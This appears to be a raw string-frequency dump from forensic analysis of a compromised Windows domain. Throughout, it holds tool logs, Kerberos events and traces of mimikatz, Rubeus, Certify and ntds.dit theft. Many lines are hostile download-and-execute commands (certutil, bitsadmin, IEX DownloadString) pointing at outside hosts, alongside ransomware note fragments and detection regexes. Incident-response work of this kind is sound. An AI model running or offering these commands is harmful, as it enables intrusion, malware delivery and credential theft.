+      3 Win32_ProcessStopTrace
+      3 Win32_ProcessStartTrace
+      3 VWin32_ProcessStartTrace", wait=5000000, namespace="ROOT/CIMV2") }, delay=2)  HitOffset,
+      3 VEN_1000&DEV_00C8&SUBSYS_01991137	+D
+      3 User: MIZAN\adm.r.cruzU
+      3 User: MIZAN\adm.r.cruz
+      3 urning L.adm.r.cruz as StableUserId for the ai0
+      3 -urlcache	P$certutil -)
+      3 ue-team/preventing-mimikatz-attacks-ed283e7ebdd.
+      3 U0Win32_Process6$
+      3 type rc4_hmac and subject: CN=adm.r.cruz1
+      3 Twith 'kubeconfig_file'
+      3 tvelociraptor-client.agenticir.5
+      3 tstddev":2991145149.371139}}}},_
+      3 tschtasks /create /sc minutes
+      3  /tr "cmd /c ping -n 900 127.0.0.1 &bitsadmin /transfer my /download /priority high http://
+      3 Tpredefinitoopretorsa.pdbInvoke-WebRequest -UriDownload del file 3 fallitopowershell -
+      3 to https://velociraptor-client.agenticir.si/control
+      3 tName":"MizanVPNUser","Validity
+      3 thinkdfir.com/2020/07/30/certutil-
+      3 	TForceLogsInMiniDump
+      3 Tcertutil
+      3 %system32%\appvclient.exe;%system32%\bootcfg.exe;%system32%\certutil.exe;%system32%\dcdiag.exe;%system32%\dfscmd.exe;%system32%\dfsdiag.exe;%system32%\dfsrdiag.exe;%system32%\dfsutil.exe;%system32%\dnscmd.exe;%system32%\dsadd.exe;%system32%\dsget.exe;%system32%\dsquery.exe;%system32%\ie4uinit.exe;%system32%\mstsc.exe;%system32%\qappsrv.exe;%system32%\spaceagent.exe;%system32%\wbengine.exe
+      3 SY2V:Arnim_Rupp/HKTL_NET_NAME_ATPMiniDump
+      3 |svchost.exe|explorer.exe|reg.exe|dllhost.exe|notepad.exe|regsvr32.exe|userinit.exe|regedit.exe|secedit.exe|calc.exe|taskmgr.exe|runonce.exe|certutil.exe|find.exe|winver.exe|hh.exe|write.exe|ctfmon.exe|gpscript.exe|net.exe|powercfg.exe|lsass.exe|tcpsvcs.exe|msfeedssync.exe|taskeng.exe|drvinst.exe|mshta.exe|dllhst3g.exe|sdiagnhost.exe|werfault.exe|sfc.exe|upnpcont.exe|wiaacmgr.exe|mmc.exe|mspaint.e
+      3 stddev":0}},"messages_read_total":6,"processing_time":{"histogram":{"count":1862,"max":438686631000,"mean":96819911726.95312,"median":568182630
+      3 -------------------- Start Creat String --------------Start Parse UserName And Password ---------------End :) --------------*.cd3*procdump.exe -ma taskkill /F /T /IM shexe.exeStrings\*.txtStrings\AccountCreat File String : ^".{1,10}~xu--USER--Find User Name In File--PASS--Find Password In File!#ALF:Y2V:Florian_Roth/CN_Honker_F4ck_Team_F4ck_3
+      3 start /c "bitsadmin /transfer 
+      3 start-bitstransfer	r(bitsadmin /
+      3 srschtasks /delete /tn "
+      3 S(kube-system*=1
+      3 shellexecute(0, "open", "certutil.exe", "-decode
+      3 = Shell("cmd /c certutil.exe -urlcache -split -f ""http://pryntstealer.com/prynt/nuild.exe"" 
+      3 = Shell("cmd /c certutil.exe -urlcache -split -f ""http://192.3.194.246/
+      3 = Shell("cmd /c certutil.exe -urlcache -split -f ""http
+      3 Shell("cmd /c certutil.exe -urlcache -split -f ""http
+      3 SELECT Name FROM Win32_Process Where Name="%s".pbipkierrqom.life/m/uac.jpg
+      3 !#SCRIPT:VBS/Win32_ProcessStart
+      3 SCRIPT:PowerShell/Mikatz!invoke-mimikatz
+      3 !#SCRIPT:New-Service
+      3 SCPT:PowerShell/DownloadString
+      3 schtasksP
+      3 schtasks.exe,S
+      3 schtasks.exe /run /tn "WinSafes
+      3 schtasks.exe /create /TN 'ProgramsUpdate\UpdateS
+      3 schtasks.exe /create /sc minute /tns
+      3 schtasks.exe /
+      3 schtasks /delete /tn *lucky* /fs
+      3 schtasks /create /tn "WindowsSystemService" /tr "\"%s\"" /sc onlogon /rl highest /fs
+      3 schtasks /create /tn \Systasks\ServiceRun /tr "C:\ProgramData\taskkill /f /im attrib.exeattrib +s +h %userprofile%\AppData\RoamingTaskmgr.exe
+      3 schtasks /create /tnC:"
+      3 schtasks /create /sc minute  /mo 1 /tn
+      3 schtasks /create
+      3 schtasks /
+      3 SAM Username         : adm.r.cruz
+      3 .Run "cmd /c bitsadmin /Transfer myDownloadJob ""
+      3 .run("certutil -encodehex ".
+      3 RunAs User: MIZAN\adm.r.cruz1b
+      3 Rubeus.Utilities.Text
+      3 Rubeus.Utilities.Memory
+      3 !RubeusPKINIT.AM
+      3 !Rubeus.Ndr.RPC_SERVER_INTERFACE32
+      3 !Rubeus.Ndr.RPC_PROTSEQ_ENDPOINT32
+      3 Rubeus.Ndr.RPC_DISPATCH_TABLE32
+      3 Rubeus.Ndr.NDR_EXPR_DESC32
+      3 Rubeus.Ndr.MIDL_SERVER_INFO32
+      3 Rubeus.Ndr.Marshal.INdrStructure.Unmarshal
+      3 Rubeus.Ndr.Marshal.INdrStructure.Marshal
+      3 Rubeus.Ndr.Marshal.INdrStructure.GetAlignment
+      3 Rubeus.Ndr.Marshal.INdrStructure
+      3 Rubeus.Ndr.Marshal
+      3 RubeusminibeusKrbCredInfoAsnEltEncryptedPAData
+      3 Rubeus.Kerberos.PAC
+      3 Rubeus.Kerberos.P	4
+      3 Rubeus.exe  474112	
+      3 RubeusException
+      3 )Rubeus.ETYPE_INFO_ENTRY+<GetChildren>d__9
+      3 +Rubeus.ETYPE_INFO2_ENTRY+<GetChildren>d__10
+      3 Rubeus.Domain
+      3 Rubeus.)! 
+      3 .rsrcExpandEnvironmentStringsAllocateLocallyUniqueIdADVAPI32.dllLsaLookupAuthenticationPackageSecur32.dllMSVCR120.dll!#ALF:Y2V:Florian_Ro/SUSP_PS1_FromBase64String_Content_Indica
+      3 \Reverse_FromBase64String
+      3 resource.php?hwid=HTTP-floodTCP-floodDownload and executeschtasks /create /tn \Start Menu\Programs\Startup\
+      3 reg add hkcu\software\microsoft\windows\currentversion\runschtasks.exe /create /scs
+      3 `","recordnumber":127862,"timestamp":[281470815936060,1796609911],"bookmark":"<BookmarkList>\r\n  
+      3 \rclone.exe
+      3 \rclone\
+      3 		RC4-HMAC-OLD-EXP</Param><Param>0x12</Param></Params><EventData><DataItem Type="System.XmlData" time="2026-12-07T04:22:17.2835670Z" sourceHealthServiceId="526ebbd4-4688-486a-b82a-3336b9c662fd"><EventData xmlns="http://schemas.microsoft.com/win/2004/08/events/event"><Data Name="TargetUserName">adm.r.cruz@CORP.MIZANCHAIN.COM</Data><Data Name="TargetDomainName">CORP.MIZANCHAIN.COM</Data><Data Name="
+      3 R&399119
+      3 QzSelect * from Win32_ProcessS
+      3 q dETag: 18117106609881991117
+      3 procdump64.exe
+      3 preauth) for: 'corp.mizanchain.com\adm.r.cruz'
+      3 Pmedium.com/blue-team/m|0ing-mimikatz-I18s-ed283e7ebdd5
+      3 	PForceLogsInMiniDump
+      3 pF:\NTDS\ntds.dit
+      3 .pdb"cmd.exe" /c schtasks /delete /tn "cofax" /f
+      3 pCreateLiveMiniDumpFile failedbP
+      3 pCORP.MIZANCHAIN.COMadm.r.cruz
+      3 pcookieclickerclone.
+      3 PASSWORD_STORE_CLEARTEXT
+      3 >> ParameterBinding(Out-String): name="InputObject"; value="Could not find a part of the path 'C:\inetpub\mizanpay\uploads\kyc\CUS-777777\ad\imds_tok_kv.json'."
+      3 pagenticir.si:4431ms
+      3 P207.0036399299114}},"
+      3 	P0adm.r.cruz
+      3 our ransomware cipherwolf has encrypted all files.deleteshadows/all/quietschtasks/create/s/tntemp\payload.exe
+      3 OpenSSH\;C:\Users\adm.r.cruz\AppData\Local\"
+      3 ,ntdsutil.exe
+      3 \n\n=== MARKER\nWROTE\nARTEX-ESC1-DA F
+      3 New-Service
+      3 NDefinition XML and retry. Valid class name example: ROOT\cimv2\Win32_Process.
+      3 msg":"Receiver C.fc399f74a8298493: Connected to https://velociraptor-client.agenticir.si/reader after waiting for limiter for 0s","t:y
+      3 mk.exe 	
+      3 MizanVPNUser4
+      3 ('MIZAN\svc_settle','<REDACTED-SMB-PASSWORD>')	k
+      3 <MIZAN\adm.r.cruz
+      3 MIZAN\adm.r.cruz
+      3 MiniDumpWriteDum&\f
+      3 MiniDumpWriteDum&^:
+      3 MiniDumpWithTokenInformation
+      3 MiniDumpWithIndirectlyReferencedMemory
+      3 MiniDumpWithInd
+      3 	 ,MiniDumpOnly2l
+      3 MiniDumpDumpWriteRetry in
+      3   mimikatz #y
+      3 \mimikatzwdigestdowngrade
+      3 mimikatzN6
+      3 mimikatz.exem
+      3 Microsoft.Windows.DebuggingTools.MiniDump
+      3 masq_certutil
+      3 	m`adm.r.cruz (NT_PRINCIPAL)
+      3 m\\Active Directory\\ntds.dit
+      3 LsasMiniDumper
+      3 LOGON32_LOGON_NETWORK_CLEARTEXT
+      3 {"log.level":"info","@timestamp":"2026-12-06T22:02:25.831Z","message":"Non-zero metrics in the last 30s","component.id":"winlog-default","component.type":"winlog","component.binary":"filebeat","component.dataset":"elastic_agent.filebeat","log.source":"winlog-default","log.logger":"monitoring","log.origin":{"file.line":191,"file.name":"log/log.go","function":"github.com/elastic/beats/v7/libbeat/mon
+      3 localstate.keyo/41/tokens.txt-NoProfile -ExecutionPolicy Bypass -Command "IEX (New-Object Net.WebClient).DownloadString('g/screen/screen.bmp\Web Data\Cookies
+      3 LOCALAPPDATA=C:\Users\adm.r.cruz\AppData\Loca
+      3 {"level":"info","msg":"Sender: Connected to https://velociraptor-client.agenticir.si/control aft
+      3 [{"level":"info","msg":"Sender: Connected to https://velociraptor-client.agenticir.si/control
+      3 {"level":"info","msg":"Receiver C.fc399f74a8298493: Connected to https://velociraptor-client.agenticir.si/reader after waiting for limiter for 0s","time":"2026-12-07T00:26:21Z"}
+      3 LCN=svc_settle,OU=S
+      3 .js;schtasks/delete/tn"+wscript.arguments(0)+"/f;wscript$env:tmp\\
+      3 jigsaw-ransomwarebitsadmin /transfer mydownloadjob /downloadreg add hkey_current_user\control panel\desktop /v wallpaperdecrypting your files now!
+      3 ive directory\ntds.ditc
+      3 istogram":{"count":89,"max":8,"mean":1.8651685393258426,"median":2,"min":1,"p75":2,"p95":3.5,"p99":8,"p999":8,"stddev":0.9965221684782778}},"source_lag_time":{"histogram":{"count":166,"max":20720784600,"mean":1758515037.3493977,"median":1058991100,"min":115623400,"p75":1464011725,"p95":7487654745.000048,"p99":20345577565.000008,"p999":20720784600,"stddev":3339281518.088556}}}},"winlog-winlog_winlo
+      3 IoRetryAsMiniDump():
+      3 Invoke-WebRequest)rIR1
+      3 (?i)(?:FromBase64String\(\s*['"]+|\s+-enc\s+|\s+-e\s+|\s+-encodedcommand\s+)([^\s'"\)]{35,})
+      3 (?i)(?:FromBase64String\(\s*['"]+|\s+-enc\s+|\s+-e\s+|\s+-encodedcommand\s+)([A-Za-z0-9+/]{32,}(==|=)?)
+      3 (?i)(?:FromBase64String\(\$)([\w_]+)
+      3 if-none-match: 18117106609881991117rT
+      3 iex(New-Object Net.Webclient).DownloadString(
+      3 ID = L.adm.r.cruz Type = Anonymous and app q}J
+      3 (?i)(?:\b(?:cat|tac|xxd|hexdump|strings|grep|awk|sed|tar|zip|unzip|7z|gzip|scp|rsync|curl|wget|nc|ncat|socat|ssh|sftp|ftp|base64|openssl|gpg|certutil|powershell|pwsh|iex|invoke-expression
+      3  @(?i)\badm.r.cruz\b|\bmzcadmin\b
+      3 hV!#ALF:Y2V:Florian_Roth/MiniDumpTest_msdsc
+      3  https://velociraptor-client.agenticir.si/reader after waiting for limiter for 0s","time":"2026-12-07T02:54:13Z"}
+      3  https://velociraptor-client.agenticir.si/control
+      3 http://requestbin.net/r/163xiqa1powershell -Command ""(new-object net.webclient).DownloadString
+      3 %HOMEPATH=\Users\adm.r.cruz6P
+      3 HOMEPATH=\Users\adm.r.cruz)
+      3 HMiniDumpWithFullMem
+      3 H in C:\\Temp\\artx\\ifm\nifm: q\nC:\\Windows\\system32\\ntdsutil.exe: q\n
+      3 HForceLogsInMiniDump#`
+      3 HForceLogsInMiniDump#
+      3 HForceLogsInMiniDump"
+      3 H965507833.8199911}}F|
+      3 H":675267271483.99911
+      3 h= 18117106609881991117, old	:P= 3498003675106647572QG
+      3 H027e39911e730772
+      3 gT\rclone\
+      3 G(&(sAMAccountName=svc_settle)(objectClass=user
+      3 \.Get("Win32_Process")obj
+      3 GET /uploads/kyc/CUS-777777/mk.exe HTTP/1.1
+      3 ::FromBase64String("UEs:
+      3 ::FromBase64String("TVq:
+      3 `FromBase64Strings( pMatch	S0->m_wstrHHMM,R
+      3 F igo	10250
+      3 f!comsvcs.dll
+      3 f!bitsadmin.exe
+      3 Failed to read settings for MiniDumpDir
+      3 {F69911D9-E05B-49DA-9CAD-C22FE191AF50
+      3 {F5F56570-1A4E-47FE-9911-573DB60949F&
+      3 ), "exe"schtasks /create /tn wordtest /tr 
+      3 executing mimikatze
+      3       example: kube-system
+      3 eWnorth koreahttp://ksi/spy/spy\help.txtspy\doc.php__shellcode__vbs obscure OK..vbsobscertutil -f -
+      3 /event"><Data Name="TargetUserName">adm.r.cruz@R
+      3 ETag: 18117106609881991117
+      3 End time: 202612062102501f
+      3 ed to https://velociraptor-client.agenticir.si/control)
+      3 e66d8213-210c-42e8-9911-e3171f34a171
+      3 d=== stage\nnt authority\\system\nCertify.exe 995840\nmk.exe 1355264\nRubeus.exe 474112\n=== CERTIFY\n	
+      3 <DownloadStringTaskAsync>b__0
+      3 DownloadStringTaskAsync
+      3 DownloadStringAsyncCallback
+      3 DownloadStringAsync
+      3 dntdsutil_shadowcopy_access
+      3 DName:		adm.r.cruz@K
+      3 D::FromBase64String("H4s:
+      3 Description><LCID>1033</LCID><Params><Param>adm.r.cruz@CORP.MIZANCHAIN.COM</Param><Param>CORP.MIZANCHAIN.COM</Param><Param>dc01$</Param><Param>S-1-5-21-2125119760-3374649821-188723107-1000</Param><Param>0x40800000</Param><Param>0x12</Param><Param>::ffff:10.10.1.25</Param><Param>58507</Param><Param>0x0</Param><Param>{a6
+      3 D).DownloadString('>
+      3 DCertify.exe 995840
+      3    dc01  DNS records: 3/3   svc_settle enabled
+      3 <C:\Users\adm.r.cruz\AppData\Local\Microsoft\Windows\WebCache\
+      3 C:\Users\adm.r.cruz\AppData\Local'
+      3 /c schtasks /create /tn myapp /tr Ra
+      3 /c schtasks /create /sc onstart /tn "adobe u
+      3 = CreateObject("winmgmts:Win32_Process").Create(
+      3 CommonInit(): MiniDump failed to initialize
+      3 c!microsoft-w..-deployment_31bf3856ad364e35_10.0.26100.1591_9911b3995b0d6251
+      3 |-client.agenticir.si/server.pem. Secret mustINFO:winpmem: Copying 15435 pages (0x3c4b000) from 0x4c00000
+      3 chisel.D
+      3 = Channel='Security' RecordId='999111' IsCurrent='true'/>\r\n</2Z
+      3 certutil -urlcache
+      3 certutilJ'
+      3 certutil -hashfile&
+      3 &certutil-f-decode
+      3 certutil.exe -urlcache -split -fmsiexec	Z
+      3 certutil.exe -urlcache -split -f http://down.us-hack.ru/wget.execopy /y wget.exe %windir%\system32\taskkill /im svshosb.exe -freg add "hkcu\software\microsoft\windows\currentversion\policies\system" /v '"disabletaskmgr" /d 1 /t reg_dword /fwget http://down.us-hack.ru/agwl.exec:\windows\tasks\hook\svchosts.exe
+      3 certutil.exe -urlcache -split -f httpblackmoon runtime error
+      3 @certutil.exe|find	
+      3 certutil.exe|c65a759b38ee0957
+      3 && certutil -decode
+      3 certutil -decode
+      3 certutil -
+      3 Certify.exe
+      3 CD_9C89CD12D6BC26922A4DCAAA9B4707FCF99911A5CC1919F958629CE9DE116F55.2729.3099123184.157
+      3 CD_49844BBFC96404D65D55FCDEE9A5600B03E3ADA7C6190D9FBE82C292C1309911.2797.3030902297.954
+      3 c:\certutil\
+      3 /c bitsadmin /transfer job_%x /download /priority normal-urlcache -split -f "%s" "%sTrojan:Win64/Runner.AHB!MTB
+      3 B@	PForceLogsInMiniDump
+      3 bitsadmin /transfer "%s" %s %sb
+      3 bitsadmin /transfer myjob /download /priority high https://www.dropbox.com/s/
+      3  bitsadmin/transfer
+      3 bitsadmin_transfer
+      3 bitsadmin.*http)k
+      3 \bitsadmin.exe
+      3 bitsadmin_change_to_no_proxy.bat
+      3 bhetag = 1811710660988199111721
+      3 Behavior:Win32/Mhstacertutil.A
+      3 Bcertutil -urlcache -split -fc
+      3 ":{"batch_read_period":{"histogram":{"count":9214,"max":7009051000,"mean":1599112111.5234375,"median":1009443350,"min":46806500,"p75":2002440571
+      3 ARTEX-marker
+      3 ARTEX-ESC1-PKINIT 2026-12-06T20:55:44.9303014+00:00 host=dc01	
+      3 :ARTEX-ESC1-DA 2026-12-06T20:54:56.6782614+00:00 host=dc01
+      3 aHbitsadmin/transfer8
+      3 AgentRepeatedLog Verbose: 5 : [00000011] 2026-12-06T21:04:59.272Z Trying to download VMSettingsProfile with etag 18117106609881991117
+      3 adm.r.cruzV
+      3 adm.r.cruz@KK
+      3 (adm.r.cruz@J
+      3 adm.r.cruz@CORP.MIZANCHAIN.COM6
+      3 adm.r.cruz@corp.mizanchain.com0
+      3 adm.r.cruz@CORP.MIZANCHAIN.COM~ 
+      3 adm.r.cruz\AppData\Local\Microsoft
+      3 adm.r.cruz2\
+      3 adm.r.cruz)
+      3 99":20044055651.99999,"p999":20720784600,"stddev":2991145149.371139}}}},"winlog-winlog_winlogs-f3f942ac-9d49-4baa-9b87-754f4e11b0a6":{"winlog-winlog_winlogs-f3f942ac-9d49-4baa-9b87-754f4e11b0a6::winlog-winlog_winlogs-f3f942ac-9d49-4baa-9b87-754f4e11b0a6":{"batch_read_period":{"histogram":{"count":1,"max":626271667500,"mean":626271667500,"median":626271667500,"min":626271667500,"p75":626271667500,"
+      3 991165*
+      3 8NAME=adm.r.cruz
+      3 8MiniDumpWithUnl2
+      3 8991145149.37113s
+      3 8991145149.37113ro
+      3 8899113281.73828	
+      3 81130   \nRubeus	C 474112 \n	
+      3 <7f269c927989911f4522f190de711763e86c3d4c0403eeda2c2f82e99cb02
+      3 :<7e89bd99117b8fe0
+      3 799119
+      3 `6905279627659399113263569398956308152294913554433653942643Describes pod affinity scheduling rules
+      3 6905279627659399113263569398956308152294913554433653942643"
+      3 5ntds lm/ntlm hash dumperntds_decode-d <ntds.dit>!#ALFPER:Trojan:Win64/SunbakedBanjo.B!dha
+      3 .5,"median":3,"min":1,"p75":7,"p95":14,"p99":14,"p999":14,"stddev":4.153311931459037}},"source_lag_time":{"histogram":{"count":36,"max":436577858900,"mean":111837736277.77777,"median":890366500,"min":19686400,"p75":331475867150,"p95":435728392700,"p99":436577858900,"p999":436577858900,"stddev":185643401357.32886}}}},"winlog-system_security-6cec8d24-fd1c-46a4-ae7c-55bbabde8850":{"events_pipeline_pu
+      3 5   dc01  DNS records: 3/3   svc_settle
+      3 @5736999911.230469
+      3 4svc_settle
+      3 4MiniDumpFilter.
+      3 4bitsadmin.*htt6`
+      3 4678   \nCertify.exe 995840 \njob.ps1     170    \nmk.ex
+      3 431025082555Z0
+      3  410250580
+      3 (,3af!ntdsutil
+      3 @38.49911578570127jh
+      3 3728e933284ce638d06fcf1cbe921096e102508bd370d6d23137d3271ee57338
+      3 361025083600Z0I1
+      3 15,"max":1932128386500,"mean":182698378180,"median":30009102500,"min":2036664100,"p75":151437533700,"p95Ba
+      3 @11.09911184623930sr|
+      3 10250;
+      3 100099115
+      3 0usingcertutil
+      3 0schtasks/run/tn
+      3 0ngComputer>dc01.corp.mizanchain.com</LoggingComputer><EventNumber>4769</EventNumber><EventCategory>14337</EventCategory><EventLevel>0</EventLevel><UserName>N/A</UserName><RawDescription>Microsoft-Windows-Security-Auditing</RawDescription><LCID>1033</LCID><Params><Param>adm.r.cruz@CORP.MIZANCHAIN.COM</Param><Param>CORP.MIZANCHAIN.COM</Param><Param>ldap/dc01.corp.mizanchain.com</	t
+      3 0certutil.exe;.
+      3 0.agenticir.si
+      3 |09a9708a9991144632614db2e6876d3c
+      3 04F99115FB808626
+      3 	0$kubeconfig	
+      3 $s.Filter='(&(objectClass=user)(sAMAccountName=adm.r.cruz))'
+      3 $rclone_box-
+      3 $adm.r.cruzO
+      3 $adm.r.cruz:
+      3 ?$adm.r.cruz
+      3 $3000910250
+      2 zPClient: adm.r.cruz @ J
+      2 Z.com/win/2004/08/events/event"><Data Name="TargetUserName">adm.r.cruz@CORP.MIZANCHAIN.COM</9
+      2 Y>> ParameterBinding(): name="out"; value="C:\inetpub\mizanpay\uploads\kyc\CUS-777777\ad"
+      2 YKLIST\n#0>\tClient: adm.r.cruz @ CORP.MIZANCHAIN.COM\n\tServer: krbtgt/corp.mizanchain.com^<
+      2 yEtadm.r.cruz@CORP.MIZANCHAIN.COM
+      2 yCN=MizanVPNUser,CN=Certificate Templates,CN=Public Key Services,CN=Services,CN=Configuration,DC=corp,DC=mizanchain,DC=com0
+      2 yaml:"kubeconfig_file"
+      2 xRubeus.Utilities.Memory
+      2 x86_microsoft-windows-d..ommandline-ntdsutil_31bf3856ad364e35_none_2c995d82f51e5a7c
+      2 x730cf21a80199e72b7f6509911cbe74
+      2 www.velocidex.com/golang/velociraptor/vql/windows.(*Win32_Process).getUsername.deferwrap1
+      2 www.velocidex.com/golang/velociraptor/vql/windows.(*Win32_Process).getUsername
+      2 www.velocidex.com/golang/velociraptor/vql/windows.(*Win32_Process).getProcessInfo
+      2 www.velocidex.com/golang/velociraptor/vql/windows.(*Win32_Process).getIOCounters
+      2 www.velocidex.com/golang/velociraptor/vql/windows.(*Win32_Process).getBinary
+      2 WMI|Win32_ProcessStartup
+      2 WLANAPI":"ea6e1609-01b5-52b4-85ae-3169911ad30
+      2 winmgmts:\\localhost\root\SecurityCenter2cmd.exe /c bitsadmin /transfer %RANDOM% /Download /PRIORITY HIGHADD HKLM\Software\Microsoft\Windows\CurrentVersion\Run /vcmd /c 
+      2 *windows.Win32_Process
+      2 *|windows update settings	*|windows updare	10250
+      2 \windows\ntds\ntds.dit
+      2 %windir%\system32\schtasks.exe
+      2 %windir%\system32\bitsadmin.exe
+      2 web01\nServer Admins:  adm.r.cruz	^
+      2  vssadmin	/Tschtasks
+      2 VQL Function %v() is not implemented for this architecture (%v). It is only available for the following platforms %v3940200619639447921227904010014361380507973927046544666794829340424572177149687032904726608825893800186160697311231939402006196394479212279040100143613805079739270465446667946905279627659399113263569398956308152294913554433653942643Retrieve rows from stored result sets. This is a one
+      2 [{"version":"1","timestampUTC":"2026-12-06T21:02:35.1323712Z","status":{"name":"RunCommand_133","operation":"Command Execution Finished","status":"success","code":0,"formattedMessage":{"lang":"en-US","message":"Finished executing command"},"substatus":[{"name":"StdOut","status":"success","code":0,"formattedMessage":{"lang":"en-US","message":"B64LEN 4200\nPFX 3149\n=== TGT\n\n   ______        _    
+      2 [{"version":"1","timestampUTC":"2026-12-06T18:17:06.3281796Z","status":{"name":"RunCommand_113","operation":"Command Execution Finished","status":"success","code":0,"formattedMessage":{"lang":"en-US","message":"Finished executing command"},"substatus":[{"name":"StdOut","status":"success","code":0,"formattedMessage":{"lang":"en-US","message":"   dc01  DNS records: 3/3   svc_settle enabled: True"}},
+      2 [{"version":"1","timestampUTC":"2026-12-06T17:25:18.1340657Z","status":{"name":"RunCommand_90","operation":"Command Execution Finished","status":"success","code":0,"formattedMessage":{"lang":"en-US","message":"Finished executing command"},"substatus":[{"name":"StdOut","status":"success","code":0,"formattedMessage":{"lang":"en-US","message":"adm.r.cruz pwdLastSet 2026-12-05 00:11:01Z\nr.cruz pwdLas
+      2 [{"version":"1","timestampUTC":"2026-12-06T15:37:34.7573886Z","status":{"name":"RunCommand_77","operation":"Command Execution Finished","status":"success","code":0,"formattedMessage":{"lang":"en-US","message":"Finished executing command"},"substatus":[{"name":"StdOut","status":"success","code":0,"formattedMessage":{"lang":"en-US","message":"   dc01  DNS records: 3/3   svc_settle enabled: True"}},{
+      2 [{"version":"1","timestampUTC":"2026-12-06T15:31:31.6554702Z","status":{"name":"RunCommand_76","operation":"Command Execution Finished","status":"success","code":0,"formattedMessage":{"lang":"en-US","message":"Finished executing command"},"substatus":[{"name":"StdOut","status":"success","code":0,"formattedMessage":{"lang":"en-US","message":"   dc01  DNS records: 3/3   svc_settle enabled: True"}},{
+      2 [{"version":"1","timestampUTC":"2026-12-06T15:27:10.2761048Z","status":{"name":"RunCommand_74","operation":"Command Execution Finished","status":"success","code":0,"formattedMessage":{"lang":"en-US","message":"Finished executing command"},"substatus":[{"name":"StdOut","status":"success","code":0,"formattedMessage":{"lang":"en-US","message":"   dc01  DNS records: 3/3   svc_settle enabled: True"}},{
+      2 [{"version":"1","timestampUTC":"2026-12-06T15:14:45.0488095Z","status":{"name":"RunCommand_71","operation":"Command Execution Finished","status":"success","code":0,"formattedMessage":{"lang":"en-US","message":"Finished executing command"},"substatus":[{"name":"StdOut","status":"success","code":0,"formattedMessage":{"lang":"en-US","message":"   dc01  DNS records: 0/3   svc_settle enabled: True"}},{
+      2 [{"version":"1","timestampUTC":"2026-12-06T14:56:41.7401495Z","status":{"name":"RunCommand_70","operation":"Command Execution Finished","status":"success","code":0,"formattedMessage":{"lang":"en-US","message":"Finished executing command"},"substatus":[{"name":"StdOut","status":"success","code":0,"formattedMessage":{"lang":"en-US","message":"   dc01  DNS records: 0/3   svc_settle enabled: True"}},{
+      2 [{"version":"1","timestampUTC":"2026-12-05T16:00:12.7905395Z","status":{"name":"RunCommand_22","operation":"Command Execution Finished","status":"success","code":0,"formattedMessage":{"lang":"en-US","message":"Finished executing command"},"substatus":[{"name":"StdOut","status":"success","code":0,"formattedMessage":{"lang":"en-US","message":"   dc01  DNS records: 0/3   svc_settle enabled: True"}},{
+      2 [{"version":"1","timestampUTC":"2026-12-05T08:26:13.7871879Z","status":{"name":"RunCommand_6","operation":"Command Execution Finished","status":"success","code":0,"formattedMessage":{"lang":"en-US","message":"Finished executing command"},"substatus":[{"name":"StdOut","status":"success","code":0,"formattedMessage":{"lang":"en-US","message":"   dc01  DNS records: 0/3   svc_settle enabled: True"}},{"
+      2 velociraptor-client.agenticir.si/control
+      2 vC:\Users\adm.r.cruz\AppData\Local\Packages\MicrosoftWindows.Client.CBS_cw5n1h2txyewy\LocalState\Search\AppsIndex.db-shm
+      2 V "/c certutil -urlcache -split -f https://docs.healthmade.org//tc.js ""%USERPROFILE%\\D
+      2 .vbs".Run cmd"schtasks /create /F /sc minute /mo"powershell 
+      2 v42299111d64c
+      2 u/u /n /s /i:http://185.104.114.115/1.sct scrobj.dll", 0, False).Run ("cmd.exe /c certutil.exe -urlcache -split -f http://185.104.114.115/123.exe sdfsdf.exe && start sdfsdf.exe").Run ("cmd.exe /c cer" + "tutil.exe -url" + "cache -sp" + "lit -f http://185.104.114.115/123.exe sdfsdf.exe && startSet oReg = GetObject("winmgmts:{impersonationLevel=impersonate}!\\.\ro" + "ot\default:" + "StdRegProv")msg
+      2 \<Users\adm.r.cruz
+      2 User Name: MIZAN\adm.r.cruz
+      2 \User: MIZAN\\adm.r.cruz"J
+      2 User: MIZAN\adm.r.cruz*
+      2 uploads/kyc/CUS-777777/Certify.exeZ
+      2 unt":24,"max":14,"mean":2.6666666666666665,"median":2,"min":1,"p75":3,"p95":12.5,"p99":14,"p999":14,"stddev":2.9107081994288304}},"received_events_total":2,"source_lag_time":{"histogram":{"count":64,"max":436577858900,"mean":63157291382.8125,"median":770199100,"min":19686400,"p75":1036835525,"p95":434314593750,"p99":436577858900,"p999":436577858900,"stddev":149775260099.79144}}}},"winlog-system_se
+      2 .txtcertutil-decode%temp%\
+      2 TUsing PKINIT with etype rc4_hmac and subject: CN=adm.r.cruz 	U
+      2 t= Shell("cmd /c certutil.exe -urlcache -split -f ""http://2.58.149.2/1.exe""
+      2 TryFromBase64String
+      2 T("powershell.exeInvoke-WebRequest http://mailicious.com/filemanager.exe -OutFile C:\\:
+      2 tplmk.exe
+      2 .tostring("hh:mm")schtasks/create/tn$
+      2 {"Timestamp":1796611959.6161997,"CPU":62.109375,"RSS":69099520,"CPUPercent":0.0031249911338342446}
+      2 This is a beta field and requires enabling DeploymentReplicaSetTerminatingReplicas feature (enabled by default).Path is the part of URLs that include service endpoints, suffixes, and parameters to use for the current proxy request to service. For example, the whole request URL is http://localhost/api/v1/namespaces/kube-system/services/elasticsearch-logging/_search?q=user:kimchy. Path is _search?q=
+      2 The Key Distribution Center (KDC) cannot find a suitable certificate to use for smart card logons, or the KDC certificate could not be verified. Smart card logon may not function correctly if this problem is not resolved. To correct this problem, either verify the existing KDC certificate using certutil.exe or enroll for a new KDC certificate.
+      2 teobject("wscript.shell")cmds=wshshell.run("bitsadmin/transferamijob/download/priorityhighhttp://
+      2 T!#BM_CopyRenamedIName_bitsadmin.exe
+      2 tadm.r.cruz@CORP.MIZANCHAIN.COM"
+      2 T: 31294962_537991133 i	
+      2 /T18117106609881991117).
+      2 System.Management.Automation.Runspaces.DotNetTypes_Format_Ps1Xml+<ViewsOf_Microsoft_Management_Infrastructure_CimInstance_root_cimv2_Win32_Process>d__30
+      2 %system32%\dpapimig.exe;%system32%\dsmgmt.exe;%system32%\easinvoker.exe;%system32%\netplwiz.exe;%system32%\ntdsutil.exe
+      2 %system32%\change.exe;%system32%\chglogon.exe;%system32%\chgport.exe;%system32%\dcdiag.exe;%system32%\dsdbutil.exe;%system32%\driverquery.exe;%system32%\eventcreate.exe;%system32%\getmac.exe;%system32%\gpresult.exe;%system32%\ksetup.exe;%system32%\net.exe;%system32%\net1.exe;%system32%\netdom.exe;%system32%\ntdsutil.exe;%system32%\openfiles.exe;%system32%\query.exe;%system32%\quser.exe;%system32%\
+      2 %system32%\certutil.exe;%system32%\efsui.exe;%system32%\mstsc.exe;%system32%\rekeywiz.exe
